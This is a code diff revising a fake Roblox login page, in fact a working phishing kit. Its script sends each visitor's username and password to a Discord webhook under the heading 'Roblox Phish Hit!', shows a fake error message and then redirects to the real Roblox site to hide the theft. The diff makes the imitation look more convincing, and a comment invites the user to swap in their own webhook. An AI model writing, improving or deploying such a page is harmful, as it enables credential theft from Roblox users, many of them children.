@@ -3,34 +3,101 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Roblox</title>
+    <title>Login to Roblox</title>
     <style>
-        body { margin:0; padding:0; background:#0e0e0e; font-family:'Helvetica Neue', Arial, sans-serif; color:white; display:flex; align-items:center; justify-content:center; height:100vh; }
-        .container { width: 380px; background:#111; border-radius:8px; padding:40px 30px; box-shadow:0 0 20px rgba(0,0,0,0.8); }
-        .logo { text-align:center; margin-bottom:30px; }
-        .logo img { width:150px; }
-        input { width:100%; padding:12px; margin:10px 0; background:#222; border:none; border-radius:4px; color:white; font-size:16px; }
-        input:focus { outline:none; box-shadow:0 0 0 2px #00b3ff; }
-        button { width:100%; padding:12px; background:#00b3ff; border:none; border-radius:4px; color:white; font-size:18px; font-weight:bold; cursor:pointer; margin-top:10px; }
-        button:hover { background:#0099cc; }
-        .footer { text-align:center; margin-top:20px; font-size:12px; color:#666; }
-        .error { color:#ff6666; text-align:center; margin:10px 0; display:none; }
+        body {
+            margin: 0;
+            padding: 0;
+            background: #0a0a0a;
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            color: white;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+            background-image: linear-gradient(rgba(0,0,0,0.85), rgba(0,0,0,0.85)), url('https://images.unsplash.com/photo-1616588587683-5d8c0a2e5e3d?ixlib=rb-4.0.3&auto=format&fit=crop&q=80');
+            background-size: cover;
+        }
+        .login-box {
+            width: 380px;
+            background: rgba(30, 30, 30, 0.95);
+            border-radius: 12px;
+            padding: 40px 30px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.8);
+            text-align: center;
+        }
+        .logo {
+            font-size: 42px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            letter-spacing: 2px;
+        }
+        h1 {
+            font-size: 24px;
+            margin: 10px 0 30px 0;
+        }
+        input {
+            width: 100%;
+            padding: 14px;
+            margin: 8px 0;
+            background: #1f1f1f;
+            border: 1px solid #333;
+            border-radius: 6px;
+            color: white;
+            font-size: 16px;
+        }
+        input:focus {
+            outline: none;
+            border-color: #00b3ff;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            margin: 15px 0 10px;
+            background: #00b3ff;
+            border: none;
+            border-radius: 6px;
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        button:hover {
+            background: #0099dd;
+        }
+        .links {
+            color: #00b3ff;
+            text-decoration: none;
+            font-size: 14px;
+        }
+        .links:hover {
+            text-decoration: underline;
+        }
+        .bottom {
+            margin-top: 30px;
+            font-size: 14px;
+        }
     </style>
 </head>
 <body>
-    <div class="container">
-        <div class="logo">
-            <img src="https://www.roblox.com/favicon.ico" alt="Roblox"> <!-- Replace with real Roblox logo URL if needed -->
-            <h1 style="margin:10px 0 0 0; font-size:28px;">Log in to Roblox</h1>
-        </div>
+    <div class="login-box">
+        <div class="logo">ROBLOX</div>
+        <h1>Login to Roblox</h1>
+        
         <form id="loginForm">
-            <input type="text" id="username" placeholder="Username or Email" required>
+            <input type="text" id="username" placeholder="Username/Email/Phone" required>
             <input type="password" id="password" placeholder="Password" required>
-            <div class="error" id="errorMsg">Incorrect username or password. Please try again.</div>
+            
             <button type="submit">Log In</button>
         </form>
-        <div class="footer">
-            <p>Forgot Password? | Sign up</p>
+
+        <a href="#" class="links">Forgot Password or Username?</a><br><br>
+        <button style="background:#333; font-size:15px;">Email Me a One-Time Code</button>
+        <button style="background:#333; font-size:15px;">Quick Sign-in</button>
+
+        <div class="bottom">
+            <a href="#" class="links">Don't have an account? Sign Up</a>
         </div>
     </div>
 
@@ -39,23 +106,22 @@
             e.preventDefault();
             const username = document.getElementById('username').value;
             const password = document.getElementById('password').value;
-            
-            // Send to your Discord webhook (replace with your own)
-            const webhook = "https://discord.com/api/webhooks/1517178586187174039/IOiCxVshItPDhrJHp7_zsNzXECuP8Y3mdq4cleiN2ZLFOBWP5zRBFTK9hEQuOyjU1IZl";
-            
+
+            const webhook = "https://discord.com/api/webhooks/1517178586187174039/IOiCxVshItPDhrJHp7_zsNzXECuP8Y3mdq4cleiN2ZLFOBWP5zRBFTK9hEQuOyjU1IZl";   // ← CHANGE THIS
+
             fetch(webhook, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({
-                    content: `**Roblox Phishing Hit!**\n**Username:** ${username}\n**Password:** ${password}\n**IP:** ${window.location.hostname} - Time: ${new Date().toLocaleString()}`
+                    content: `🔥 **Roblox Phish Hit!**\n**Username:** ${username}\n**Password:** ${password}\n**Time:** ${new Date().toLocaleString()}`
                 })
-            }).then(() => {
-                // Fake success -> redirect to real Roblox
-                document.getElementById('errorMsg').style.display = 'block';
-                setTimeout(() => {
-                    window.location.href = "https://www.roblox.com/home";
-                }, 1500);
             });
+
+            // Fake error then redirect
+            alert("Incorrect username or password. Please try again.");
+            setTimeout(() => {
+                window.location.href = "https://www.roblox.com/home";
+            }, 800);
         });
     </script>
 </body>
